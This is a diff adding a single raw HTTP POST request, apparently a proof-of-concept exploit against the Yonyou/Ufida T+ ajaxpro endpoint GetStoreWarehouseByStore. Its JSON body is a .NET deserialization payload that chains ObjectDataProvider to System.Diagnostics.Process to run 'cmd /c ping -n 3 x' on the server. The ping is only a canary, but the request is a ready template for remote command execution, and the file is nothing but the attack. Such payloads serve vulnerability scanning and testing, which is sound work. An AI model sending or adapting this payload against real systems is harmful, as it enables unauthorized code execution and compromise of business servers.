@@ -1,0 +1,24 @@
+POST /tplus/ajaxpro/Ufida.T.CodeBehind._PriorityLevel,App_Code.ashx?method=GetStoreWarehouseByStore HTTP/1.1
+Host: 
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/132.0.0.0 Safari/537.36
+Accept-Encoding: gzip, deflate
+Accept: */*
+Connection: keep-alive
+X-Ajaxpro-Method: GetStoreWarehouseByStore
+Content-Type: text/plain
+Content-Length: 553
+
+{
+ "storeID":{
+  "__type":"System.Windows.Data.ObjectDataProvider, PresentationFramework, Version=4.0.0.0, Culture=neutral, PublicKeyToken=31bf3856ad364e35",
+  "MethodName":"Start",
+  "ObjectInstance":{
+   "__type":"System.Diagnostics.Process, System, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089",
+   "StartInfo":{
+    "__type":"System.Diagnostics.ProcessStartInfo, System, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089",
+    "FileName":"cmd",
+    "Arguments":"/c ping -n 3 x"
+   }
+  }
+ }
+}
